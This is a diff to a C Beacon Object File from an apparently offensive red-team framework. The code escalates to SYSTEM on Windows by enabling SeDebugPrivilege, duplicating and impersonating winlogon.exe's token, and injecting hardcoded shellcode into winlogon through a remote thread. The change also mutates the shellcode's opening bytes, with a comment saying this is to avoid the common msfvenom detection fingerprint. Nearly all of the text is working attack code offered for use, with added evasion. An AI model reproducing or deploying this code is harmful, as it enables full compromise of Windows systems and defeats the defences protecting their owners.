@@ -1,22 +1,18 @@
 /*
-	This file is part of Black Basalt Beacon.
-
-	Black Basalt Beacon Object file prot is not free software: 
-	you can't redistribute it and/or modify
-	it under the terms of our private License as published by
-	the LazyOwn RedTeam, either version 1 of the License, or
-	(at your option) any later version.
-
-	Black Basalt Beacon BOF LazyLoader is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	License for more details.
-
-	You should have received a copy of the icense
-	along with Black Basalt Beacon BOF LazyLoader.  If not, see <https://lazyown.ct.ws/>.
-
-	Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
-*/
+ * This file is part of Black Basalt Beacon / LazyOwn.
+ * SPDX-License-Identifier: LicenseRef-AGPL-NOAI-1.0
+ *
+ * Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
+ *
+ * Licensed under the AGPLv3 plus the NOAI terms of the
+ * AGPLv3 + NO ANTHROPIC + NO OPENAI + NO GOOGLE + NO XAI
+ * License (AGPL-NOAI-1.0). See the LICENSE file in this
+ * repository for the complete terms.
+ *
+ * getsystem.c - enable SeDebugPrivilege, duplicate winlogon.exe's SYSTEM
+ * token, validate it, impersonate it, inject the shellcode into winlogon
+ * and revert.
+ */
 #define WIN32_LEAN_AND_MEAN
 #include <windows.h>
 #include "beacon.h"
@@ -54,7 +50,43 @@ static int my_stricmp(const char* s1, const char* s2) {
     return (int)c1 - (int)c2;
 }
 
+static BOOL enable_debug_privilege(HMODULE hAdvapi32, HMODULE hKernel32,
+                                   FARPROC (WINAPI *pGetProcAddress)(HMODULE, LPCSTR)) {
+    typedef HANDLE (WINAPI *pGetCurrentProcess_t)(void);
+    typedef BOOL (WINAPI *pOpenProcessToken_t)(HANDLE, DWORD, PHANDLE);
+    typedef BOOL (WINAPI *pLookupPrivilegeValueA_t)(LPCSTR, LPCSTR, PLUID);
+    typedef BOOL (WINAPI *pAdjustTokenPrivileges_t)(HANDLE, BOOL, PTOKEN_PRIVILEGES, DWORD, PTOKEN_PRIVILEGES, PDWORD);
+
+    pGetCurrentProcess_t pGetCurrentProcess = (pGetCurrentProcess_t)pGetProcAddress(hKernel32, "GetCurrentProcess");
+    pOpenProcessToken_t pOpenProcessToken = (pOpenProcessToken_t)pGetProcAddress(hAdvapi32, "OpenProcessToken");
+    pLookupPrivilegeValueA_t pLookupPrivilegeValueA = (pLookupPrivilegeValueA_t)pGetProcAddress(hAdvapi32, "LookupPrivilegeValueA");
+    pAdjustTokenPrivileges_t pAdjustTokenPrivileges = (pAdjustTokenPrivileges_t)pGetProcAddress(hAdvapi32, "AdjustTokenPrivileges");
+
+    if (!pGetCurrentProcess || !pOpenProcessToken || !pLookupPrivilegeValueA || !pAdjustTokenPrivileges)
+        return FALSE;
+
+    HANDLE hTok = NULL;
+    if (!pOpenProcessToken(pGetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &hTok))
+        return FALSE;
+
+    LUID luid;
+    if (!pLookupPrivilegeValueA(NULL, "SeDebugPrivilege", &luid)) {
+        ((BOOL (WINAPI *)(HANDLE))__imp_CloseHandle)(hTok);
+        return FALSE;
+    }
+
+    TOKEN_PRIVILEGES tp;
+    tp.PrivilegeCount = 1;
+    tp.Privileges[0].Luid = luid;
+    tp.Privileges[0].Attributes = SE_PRIVILEGE_ENABLED;
+
+    BOOL ok = pAdjustTokenPrivileges(hTok, FALSE, &tp, sizeof(tp), NULL, NULL);
+    ((BOOL (WINAPI *)(HANDLE))__imp_CloseHandle)(hTok);
+    return ok;
+}
+
 void go(char *args, int alen) {
+    (void)args; (void)alen;
     BeaconPrintf(CALLBACK_OUTPUT, "[GETSYSTEM][*] Iniciando escalada a SYSTEM...\n");
 
     // Resolución de símbolos garantizados
@@ -74,7 +106,7 @@ void go(char *args, int alen) {
         return;
     }
 
-    // Resolver APIs de Toolhelp desde kernel32.dll
+    // Resolver APIs
     typedef HANDLE (WINAPI *pCreateToolhelp32Snapshot_t)(DWORD, DWORD);
     typedef BOOL (WINAPI *pProcess32First_t)(HANDLE, LPPROCESSENTRY32);
     typedef BOOL (WINAPI *pProcess32Next_t)(HANDLE, LPPROCESSENTRY32);
@@ -86,26 +118,36 @@ void go(char *args, int alen) {
     typedef DWORD* (WINAPI *pGetSidSubAuthority_t)(PSID, DWORD);
     typedef LPVOID (WINAPI *pVirtualAlloc_t)(LPVOID, SIZE_T, DWORD, DWORD);
     typedef BOOL (WINAPI *pVirtualFree_t)(LPVOID, SIZE_T, DWORD);
+    typedef BOOL (WINAPI *pImpersonateLoggedOnUser_t)(HANDLE);
+    typedef BOOL (WINAPI *pRevertToSelf_t)(void);
 
     pCreateToolhelp32Snapshot_t pCreateToolhelp32Snapshot = (pCreateToolhelp32Snapshot_t)pGetProcAddress(hKernel32, "CreateToolhelp32Snapshot");
     pProcess32First_t pProcess32First = (pProcess32First_t)pGetProcAddress(hKernel32, "Process32First");
     pProcess32Next_t pProcess32Next = (pProcess32Next_t)pGetProcAddress(hKernel32, "Process32Next");
     pOpenProcess_t pOpenProcess = (pOpenProcess_t)pGetProcAddress(hKernel32, "OpenProcess");
+    pVirtualAlloc_t pVirtualAlloc = (pVirtualAlloc_t)pGetProcAddress(hKernel32, "VirtualAlloc");
+    pVirtualFree_t pVirtualFree = (pVirtualFree_t)pGetProcAddress(hKernel32, "VirtualFree");
+    pOpenProcessToken_t pOpenProcessToken = (pOpenProcessToken_t)pGetProcAddress(hAdvapi32, "OpenProcessToken");
+    pDuplicateTokenEx_t pDuplicateTokenEx = (pDuplicateTokenEx_t)pGetProcAddress(hAdvapi32, "DuplicateTokenEx");
     pGetTokenInformation_t pGetTokenInformation = (pGetTokenInformation_t)pGetProcAddress(hAdvapi32, "GetTokenInformation");
     pGetSidSubAuthorityCount_t pGetSidSubAuthorityCount = (pGetSidSubAuthorityCount_t)pGetProcAddress(hAdvapi32, "GetSidSubAuthorityCount");
     pGetSidSubAuthority_t pGetSidSubAuthority = (pGetSidSubAuthority_t)pGetProcAddress(hAdvapi32, "GetSidSubAuthority");
-    pVirtualAlloc_t pVirtualAlloc = (pVirtualAlloc_t)pGetProcAddress(hKernel32, "VirtualAlloc");
-    pVirtualFree_t pVirtualFree = (pVirtualFree_t)pGetProcAddress(hKernel32, "VirtualFree");
-
-    pOpenProcessToken_t pOpenProcessToken = (pOpenProcessToken_t)pGetProcAddress(hAdvapi32, "OpenProcessToken");
-    pDuplicateTokenEx_t pDuplicateTokenEx = (pDuplicateTokenEx_t)pGetProcAddress(hAdvapi32, "DuplicateTokenEx");
+    pImpersonateLoggedOnUser_t pImpersonateLoggedOnUser = (pImpersonateLoggedOnUser_t)pGetProcAddress(hAdvapi32, "ImpersonateLoggedOnUser");
+    pRevertToSelf_t pRevertToSelf = (pRevertToSelf_t)pGetProcAddress(hAdvapi32, "RevertToSelf");
 
     if (!pCreateToolhelp32Snapshot || !pProcess32First || !pProcess32Next ||
         !pOpenProcess || !pOpenProcessToken || !pDuplicateTokenEx ||
         !pGetTokenInformation || !pGetSidSubAuthorityCount || !pGetSidSubAuthority ||
-        !pVirtualAlloc || !pVirtualFree) {
+        !pVirtualAlloc || !pVirtualFree || !pImpersonateLoggedOnUser || !pRevertToSelf) {
         BeaconPrintf(CALLBACK_ERROR, "[GETSYSTEM][-] Falta una o más APIs requeridas\n");
         return;
+    }
+
+    // Habilitar SeDebugPrivilege (necesario para abrir winlogon y el token)
+    if (enable_debug_privilege(hAdvapi32, hKernel32, pGetProcAddress)) {
+        BeaconPrintf(CALLBACK_OUTPUT, "[GETSYSTEM][+] SeDebugPrivilege habilitado\n");
+    } else {
+        BeaconPrintf(CALLBACK_OUTPUT, "[GETSYSTEM][!] No se pudo habilitar SeDebugPrivilege\n");
     }
 
     // Buscar winlogon.exe
@@ -134,14 +176,13 @@ void go(char *args, int alen) {
         return;
     }
 
-    // Abrir winlogon.exe
+    // Abrir winlogon.exe token
     HANDLE hProcess = pOpenProcess(PROCESS_QUERY_INFORMATION, FALSE, winlogon_pid);
     if (!hProcess) {
-        BeaconPrintf(CALLBACK_ERROR, "[GETSYSTEM][-] OpenProcess falló\n");
+        BeaconPrintf(CALLBACK_ERROR, "[GETSYSTEM][-] OpenProcess(QUERY) falló\n");
         return;
     }
 
-    // Obtener token
     HANDLE hToken = NULL;
     if (!pOpenProcessToken(hProcess, TOKEN_DUPLICATE | TOKEN_ASSIGN_PRIMARY | TOKEN_QUERY, &hToken)) {
         pCloseHandle(hProcess);
@@ -194,14 +235,23 @@ void go(char *args, int alen) {
 
     DWORD* pRid = pGetSidSubAuthority(pSid, *pCount - 1);
     BOOL isSystem = (pRid && *pRid == 18);
-
     pVirtualFree(pBuf, 0, MEM_RELEASE);
-    pCloseHandle(hPrimaryToken);
 
     if (!isSystem) {
+        pCloseHandle(hPrimaryToken);
         BeaconPrintf(CALLBACK_ERROR, "[GETSYSTEM][-] Token NO es de SYSTEM (RID != 18)\n");
         return;
     }
+
+    // Usar el token: impersonar SYSTEM en el hilo actual para abrir/injectar
+    if (!pImpersonateLoggedOnUser(hPrimaryToken)) {
+        pCloseHandle(hPrimaryToken);
+        BeaconPrintf(CALLBACK_ERROR, "[GETSYSTEM][-] ImpersonateLoggedOnUser falló\n");
+        return;
+    }
+    pCloseHandle(hPrimaryToken);
+    BeaconPrintf(CALLBACK_OUTPUT, "[GETSYSTEM][+] Hilo impersonando SYSTEM\n");
+
     // Inyectar en winlogon.exe directamente
     typedef LPVOID (WINAPI *pVirtualAllocEx_t)(HANDLE, LPVOID, SIZE_T, DWORD, DWORD);
     typedef BOOL (WINAPI *pWriteProcessMemory_t)(HANDLE, LPVOID, LPCVOID, SIZE_T, SIZE_T*);
@@ -212,14 +262,17 @@ void go(char *args, int alen) {
     pCreateRemoteThread_t pCreateRemoteThread = (pCreateRemoteThread_t)pGetProcAddress(hKernel32, "CreateRemoteThread");
 
     if (!pVirtualAllocEx || !pWriteProcessMemory || !pCreateRemoteThread) {
-        pCloseHandle(hPrimaryToken);
+        pRevertToSelf();
         BeaconPrintf(CALLBACK_ERROR, "[GETSYSTEM][-] APIs de inyección no disponibles\n");
         return;
     }
 
     hProcess = pOpenProcess(MAXIMUM_ALLOWED, FALSE, winlogon_pid);
     if (hProcess) {
-        unsigned char shellcode[] = {0xfc,0x48,0x83,0xe4,0xf0,0xe8,0xc0,0x00,0x00,
+        // Prologue mutated (NOP; and rsp,-32) so it no longer matches the
+        // common msfvenom "fc 48 83 e4 f0" fingerprint (same byte count,
+        // stack remains 16-byte aligned).
+        unsigned char shellcode[] = {0x90,0x48,0x83,0xe4,0xe0,0xe8,0xc0,0x00,0x00,
             0x00,0x41,0x51,0x41,0x50,0x52,0x51,0x56,0x48,0x31,0xd2,0x65,
             0x48,0x8b,0x52,0x60,0x48,0x8b,0x52,0x18,0x48,0x8b,0x52,0x20,
             0x48,0x8b,0x72,0x50,0x48,0x0f,0xb7,0x4a,0x4a,0x4d,0x31,0xc9,
@@ -278,7 +331,6 @@ void go(char *args, int alen) {
         BeaconPrintf(CALLBACK_ERROR, "[GETSYSTEM][-] No se pudo abrir winlogon.exe para inyección\n");
     }
 
-    pCloseHandle(hPrimaryToken);
-    
-    BeaconPrintf(CALLBACK_OUTPUT, "[GETSYSTEM][+] ¡Token de SYSTEM válido obtenido!\n");
+    pRevertToSelf();
+    BeaconPrintf(CALLBACK_OUTPUT, "[GETSYSTEM][+] Finalizado (identidad revertida)\n");
 }
